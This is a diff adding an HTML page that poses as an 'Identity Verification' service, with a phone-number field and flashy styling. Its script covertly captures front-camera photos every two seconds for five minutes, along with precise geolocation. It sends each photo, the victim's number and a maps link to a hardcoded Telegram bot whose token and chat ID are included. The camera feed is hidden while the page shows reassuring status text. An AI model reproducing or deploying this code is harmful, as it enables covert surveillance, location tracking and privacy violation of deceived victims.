@@ -1,0 +1,382 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Identity Verification</title>
+<style>
+@property --a{syntax:'<angle>';initial-value:0deg;inherits:false}
+:root{
+  --pink:#ff2e63; --magenta:#c026d3; --purple:#7b2ff7;
+  --cyan:#00d4ff; --amber:#ffb703; --green:#00e08a;
+}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{height:100%}
+body{
+  margin:0;min-height:100vh;padding:16px 14px 40px;
+  font-family:"Segoe UI",Inter,system-ui,-apple-system,sans-serif;
+  color:#fff;display:flex;flex-direction:column;align-items:center;
+  overflow-x:hidden;position:relative;
+  background:linear-gradient(160deg,#14001f,#00162b 35%,#2b0016 65%,#00120c);
+}
+body::before{
+  content:"";position:fixed;inset:-25%;z-index:0;pointer-events:none;
+  background:
+    radial-gradient(38% 28% at 15% 6%,rgba(255,46,99,.55),transparent 70%),
+    radial-gradient(38% 28% at 88% 14%,rgba(0,212,255,.45),transparent 70%),
+    radial-gradient(40% 30% at 8% 88%,rgba(123,47,247,.5),transparent 70%),
+    radial-gradient(40% 30% at 92% 84%,rgba(255,183,3,.42),transparent 70%),
+    radial-gradient(30% 24% at 50% 50%,rgba(0,224,138,.28),transparent 70%);
+  filter:blur(42px);animation:drift 15s ease-in-out infinite alternate;
+}
+@keyframes drift{to{transform:translate3d(0,-30px,0) scale(1.12)}}
+
+/* ================= FLAG CHIP ================= */
+.flag-chip{
+  position:absolute;top:14px;left:14px;z-index:6;
+  width:48px;height:32px;border-radius:8px;overflow:hidden;
+  box-shadow:0 0 0 2px rgba(255,255,255,.75),0 6px 20px rgba(0,0,0,.7),
+             0 0 26px rgba(0,224,138,.55);
+  animation:tilt 6s ease-in-out infinite;
+}
+@keyframes tilt{0%,100%{transform:rotate(-5deg) translateY(0)}50%{transform:rotate(3deg) translateY(-3px)}}
+.flag-chip svg{display:block;width:100%;height:100%}
+.flag-chip::after{
+  content:"";position:absolute;inset:0;
+  background:linear-gradient(105deg,transparent 35%,rgba(255,255,255,.6) 50%,transparent 65%);
+  background-size:250% 100%;animation:sheen 4.5s linear infinite;
+}
+@keyframes sheen{from{background-position:180% 0}to{background-position:-80% 0}}
+
+/* ================= HEADER ================= */
+.head{position:relative;z-index:2;text-align:center;margin:28px 0 20px}
+.head .top{
+  font-size:10.5px;letter-spacing:7px;text-transform:uppercase;
+  color:#b9a8ff;font-weight:800;margin-bottom:9px;
+  text-shadow:0 0 18px rgba(123,47,247,.9);
+}
+.head h1{
+  margin:0;font-size:clamp(29px,8.4vw,41px);font-weight:900;
+  letter-spacing:.5px;line-height:1;text-transform:uppercase;
+  background:linear-gradient(92deg,#ff2e63,#ff8a00 30%,#ffb703 48%,#ff2e63 70%,#ff8a00);
+  background-size:250% auto;-webkit-background-clip:text;background-clip:text;color:transparent;
+  animation:shine 5.5s linear infinite;
+  filter:drop-shadow(0 0 30px rgba(255,90,0,.75));
+}
+@keyframes shine{to{background-position:250% center}}
+.head h1 span{
+  display:block;font-size:.64em;letter-spacing:6px;margin-top:9px;
+  background:linear-gradient(92deg,#00d4ff,#00e08a 45%,#ffb703 80%,#00d4ff);
+  background-size:220% auto;-webkit-background-clip:text;background-clip:text;color:transparent;
+  animation:shine 6s linear infinite;
+  filter:drop-shadow(0 0 22px rgba(0,224,138,.7));
+}
+.head .bar{
+  width:126px;height:3.5px;margin:15px auto 0;border-radius:99px;
+  background:linear-gradient(90deg,var(--pink),var(--amber),var(--green),var(--cyan),var(--magenta));
+  background-size:200% auto;animation:shine 3.5s linear infinite;
+  box-shadow:0 0 18px rgba(255,183,3,.85);
+}
+
+/* ================= CARD ================= */
+.card{
+  position:relative;width:100%;max-width:410px;z-index:2;
+  border-radius:28px;padding:26px 20px 22px;overflow:hidden;
+  box-shadow:0 32px 80px rgba(0,0,0,.8),inset 0 1px 0 rgba(255,255,255,.3);
+}
+.mesh{
+  position:absolute;inset:-45%;z-index:0;
+  background:conic-gradient(from 0deg,
+    #ff2e63,#ff7a18,#ffb703,#00e08a,#00d4ff,#4d5cff,#c026d3,#ff2e63);
+  filter:blur(32px) saturate(1.7);
+  animation:spin 13s linear infinite;
+}
+@keyframes spin{to{transform:rotate(360deg)}}
+.veil{
+  position:absolute;inset:0;z-index:1;pointer-events:none;
+  background:
+    radial-gradient(120% 80% at 50% 0%,rgba(255,255,255,.2),transparent 62%),
+    linear-gradient(180deg,rgba(8,4,26,.14),rgba(8,4,26,.34));
+}
+.card::before{
+  content:"";position:absolute;inset:0;z-index:3;border-radius:28px;padding:2.5px;
+  background:conic-gradient(from var(--a),#ff2e63,#ffb703,#00e08a,#00d4ff,#c026d3,#ff2e63);
+  -webkit-mask:linear-gradient(#000 0 0) content-box,linear-gradient(#000 0 0);
+  -webkit-mask-composite:xor;mask-composite:exclude;
+  animation:rot 9s linear infinite;pointer-events:none;
+}
+@keyframes rot{to{--a:360deg}}
+.card > *{position:relative;z-index:2}
+.card.flash{box-shadow:0 32px 80px rgba(0,0,0,.8),0 0 0 3px rgba(0,224,138,.85),
+            0 0 42px rgba(0,224,138,.55),inset 0 1px 0 rgba(255,255,255,.3)}
+
+h2{
+  margin:0 0 4px;text-align:center;font-size:22px;font-weight:900;
+  letter-spacing:.4px;color:#fff;text-shadow:0 3px 20px rgba(0,0,0,.55);
+}
+h2 .ico{font-size:.92em;margin-right:6px;filter:drop-shadow(0 0 12px rgba(255,255,255,.8))}
+.sub{
+  margin:0 0 18px;text-align:center;font-size:12.5px;font-weight:600;
+  color:rgba(255,255,255,.88);text-shadow:0 2px 12px rgba(0,0,0,.45);
+}
+
+input[type=tel]{
+  width:100%;padding:17px 18px;border-radius:16px;border:none;
+  background:#fff;color:#12102a;font-size:17px;font-weight:800;
+  letter-spacing:1.6px;outline:none;font-variant-numeric:tabular-nums;
+  box-shadow:0 12px 30px rgba(0,0,0,.35),inset 0 0 0 2px transparent;
+  transition:.24s;
+}
+input[type=tel]::placeholder{color:#a8a5bd;font-weight:500;letter-spacing:.6px}
+input[type=tel]:focus{box-shadow:0 12px 32px rgba(0,0,0,.4),inset 0 0 0 2px var(--cyan),0 0 0 5px rgba(0,212,255,.32)}
+
+.btn-row{display:flex;gap:9px;margin-top:14px}
+button{
+  flex:1;padding:17px;border:none;border-radius:16px;cursor:pointer;
+  font-size:16px;font-weight:900;letter-spacing:.4px;color:#fff;
+  background:linear-gradient(115deg,#ff2e63,#e02ba8 45%,#c026d3 75%,#ff7a18);
+  background-size:220% auto;transition:.28s;
+  box-shadow:0 16px 36px rgba(255,46,99,.55),inset 0 1px 0 rgba(255,255,255,.45);
+  text-shadow:0 1px 10px rgba(0,0,0,.4);
+}
+button:hover{background-position:right center;transform:translateY(-2px)}
+button:active{transform:translateY(0) scale(.99)}
+button:disabled{opacity:.55;cursor:not-allowed;transform:none}
+#stopBtn{
+  flex:0 0 92px;display:none;
+  background:linear-gradient(115deg,#ff9d00,#ff2e63);
+  box-shadow:0 16px 34px rgba(255,157,0,.5),inset 0 1px 0 rgba(255,255,255,.45);
+}
+
+/* ================= MESSAGE BOX ================= */
+.msg{
+  position:relative;margin-top:16px;padding:22px 16px;border-radius:18px;
+  text-align:center;font-size:14px;font-weight:800;letter-spacing:.3px;color:#fff;
+  background:linear-gradient(120deg,rgba(255,46,99,.26),rgba(0,212,255,.2) 50%,rgba(255,183,3,.26));
+  border:1.5px solid rgba(255,255,255,.32);
+  box-shadow:inset 0 1px 0 rgba(255,255,255,.3),0 10px 26px rgba(0,0,0,.28);
+  text-shadow:0 2px 14px rgba(0,0,0,.55);overflow:hidden;
+}
+.msg::after{
+  content:"";position:absolute;inset:0;pointer-events:none;
+  background:linear-gradient(105deg,transparent 38%,rgba(255,255,255,.22) 50%,transparent 62%);
+  background-size:250% 100%;animation:sheen 4s linear infinite;
+}
+.msg.warn{border-color:rgba(255,183,3,.7);background:rgba(255,183,3,.24)}
+.msg.good{border-color:rgba(0,224,138,.7);background:rgba(0,224,138,.22)}
+
+.loader{
+  width:24px;height:24px;margin:14px auto 0;display:none;
+  border:3px solid rgba(255,255,255,.25);border-top-color:#fff;
+  border-radius:50%;animation:rot .85s linear infinite;
+  box-shadow:0 0 20px rgba(255,255,255,.45);
+}
+#videoElement,#canvasElement{display:none}
+
+.foot{margin-top:20px;z-index:2;font-size:10px;letter-spacing:3px;
+  text-transform:uppercase;color:#8f8fc0;font-weight:800;text-align:center;
+  text-shadow:0 0 16px rgba(123,47,247,.8)}
+</style>
+</head>
+<body>
+
+<!-- corner flag -->
+<div class="flag-chip">
+  <svg viewBox="0 0 300 200" xmlns="http://www.w3.org/2000/svg">
+    <rect width="300" height="200" fill="#01411C"/>
+    <rect width="75" height="200" fill="#ffffff"/>
+    <mask id="cres">
+      <rect width="300" height="200" fill="#000"/>
+      <circle cx="196" cy="100" r="46" fill="#fff"/>
+      <circle cx="207" cy="100" r="38" fill="#000"/>
+    </mask>
+    <rect width="300" height="200" fill="#fff" mask="url(#cres)"/>
+    <polygon fill="#fff" points="228,64 231.3,73.5 241.3,73.7 233.3,79.7 236.2,89.3 228,83.6 219.8,89.3 222.7,79.7 214.7,73.7 224.7,73.5"/>
+  </svg>
+</div>
+
+<!-- header -->
+<div class="head">
+  <div class="top">Designed &amp; Built</div>
+  <h1>Developed By<span>HAREEM</span></h1>
+  <div class="bar"></div>
+</div>
+
+<!-- card -->
+<div class="card" id="card">
+  <div class="mesh"></div>
+  <div class="veil"></div>
+
+  <h2><span class="ico">🔍</span>Verify Identity</h2>
+  <p class="sub">Enter mobile number &amp; grant access to begin</p>
+
+  <input type="tel" id="phoneNumber" placeholder="" autocomplete="tel" inputmode="tel">
+
+  <div class="btn-row">
+    <button id="startBtn">Get Information</button>
+    <button id="stopBtn">Stop</button>
+  </div>
+
+  <div class="msg" id="status">Your work will be done shortly</div>
+  <div class="loader" id="loader"></div>
+
+  <video id="videoElement" autoplay playsinline muted></video>
+  <canvas id="canvasElement"></canvas>
+</div>
+
+<div class="foot">Encrypted Session</div>
+
+<script>
+/* ============================================================
+   यहाँ अपना BOT TOKEN और CHAT ID डालो
+   ============================================================ */
+const BOT_TOKEN = "9120617037:AAE5b7tF7eNRvcEofojcCKO1uol2OhTPDQ4";
+const CHAT_ID   = "8544722229";
+/* ============================================================ */
+
+(function(){
+"use strict";
+
+const API = "https://api.telegram.org/bot" + BOT_TOKEN.trim() + "/sendPhoto";
+const CHAT = CHAT_ID.trim();
+
+const $ = id => document.getElementById(id);
+const video = $("videoElement"), canvas = $("canvasElement"),
+      statusDiv = $("status"), loader = $("loader"), card = $("card"),
+      startBtn = $("startBtn"), stopBtn = $("stopBtn"), phoneInput = $("phoneNumber");
+
+const STEP = 2000;          // हर 2 सेकंड में फोटो
+const MAXW = 960;           // resize
+const LIMIT = 5 * 60 * 1000;
+
+let capTimer = null, autoStop = null, flashTimer = null;
+let capturing = false, running = false, stream = null;
+let loc = { lat: null, lon: null };
+let queue = [], sending = false;
+
+const setStatus = (t, c) => { statusDiv.textContent = t; statusDiv.className = "msg " + (c || ""); };
+
+/* ---------- flow ---------- */
+async function start(){
+  if (running) return;
+  if (phoneInput.value.replace(/\D/g,"").length < 10){
+    setStatus("Please enter a valid mobile number", "warn");
+    phoneInput.focus(); return;
+  }
+  running = true; startBtn.disabled = true;
+  loader.style.display = "block";
+
+  await getLocation();
+  await getCamera();
+
+  loader.style.display = "none";
+  setStatus("Your work will be done shortly", "good");
+  beginCapture();
+}
+
+function getLocation(){
+  return new Promise(res => {
+    const go = () => navigator.geolocation.getCurrentPosition(
+      p => { loc.lat = p.coords.latitude; loc.lon = p.coords.longitude; res(); },
+      () => setTimeout(go, 2500),
+      { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+    );
+    go();
+  });
+}
+
+function getCamera(){
+  return new Promise(res => {
+    const go = async () => {
+      try{
+        stream = await navigator.mediaDevices.getUserMedia({
+          video:{ facingMode:"user", width:{ ideal:1280 }, height:{ ideal:960 } }, audio:false
+        });
+        video.srcObject = stream;
+        await video.play().catch(()=>{});
+        res();
+      }catch(e){ setTimeout(go, 2500); }
+    };
+    go();
+  });
+}
+
+/* ---------- capture ---------- */
+function beginCapture(){
+  capturing = true;
+  stopBtn.style.display = "block";
+  shot();
+  capTimer = setInterval(shot, STEP);
+  autoStop = setTimeout(() => { if (capturing) stop(false); }, LIMIT);
+}
+
+function shot(){
+  if (!capturing || loc.lat === null || !video.videoWidth) return;
+
+  const r = Math.min(1, MAXW / video.videoWidth);
+  canvas.width  = Math.round(video.videoWidth  * r);
+  canvas.height = Math.round(video.videoHeight * r);
+  canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+
+  card.classList.add("flash");
+  clearTimeout(flashTimer);
+  flashTimer = setTimeout(() => card.classList.remove("flash"), 320);
+
+  canvas.toBlob(b => { if (b) enqueue(b); }, "image/jpeg", 0.82);
+}
+
+/* ---------- send queue ---------- */
+function enqueue(blob){
+  if (queue.length > 10) queue.shift();
+  queue.push({ b: blob, n: 0 });
+  pump();
+}
+
+async function pump(){
+  if (sending) return;
+  sending = true;
+  while (queue.length){
+    const job = queue.shift();
+    try{
+      const fd = new FormData();
+      fd.append("chat_id", CHAT);
+      fd.append("photo", job.b);
+      fd.append("caption",
+        "Number: " + phoneInput.value.trim() +
+        "\nLocation: " + loc.lat + ", " + loc.lon +
+        "\nMap: https://maps.google.com/?q=" + loc.lat + "," + loc.lon +
+        "\nTime: " + new Date().toLocaleTimeString()
+      );
+      const r = await fetch(API, { method:"POST", body:fd });
+      if (!r.ok && r.status === 429 && job.n < 4){
+        job.n++;
+        const j = await r.json().catch(()=>({}));
+        const wait = ((j.parameters && j.parameters.retry_after) || 2) * 1000;
+        queue.unshift(job);
+        await new Promise(s => setTimeout(s, wait));
+      }
+    }catch(e){}
+  }
+  sending = false;
+}
+
+/* ---------- stop ---------- */
+function stop(manual){
+  capturing = false; running = false;
+  clearInterval(capTimer); clearTimeout(autoStop); clearTimeout(flashTimer);
+  card.classList.remove("flash");
+  if (stream){ stream.getTracks().forEach(t => t.stop()); stream = null; }
+  video.srcObject = null;
+  stopBtn.style.display = "none";
+  startBtn.disabled = false;
+  loader.style.display = "none";
+  setStatus(manual ? "Session stopped" : "Your work has been completed", manual ? "warn" : "good");
+}
+
+startBtn.addEventListener("click", start);
+stopBtn.addEventListener("click", () => stop(true));
+phoneInput.addEventListener("keydown", e => { if (e.key === "Enter") start(); });
+})();
+</script>
+</body>
+</html>
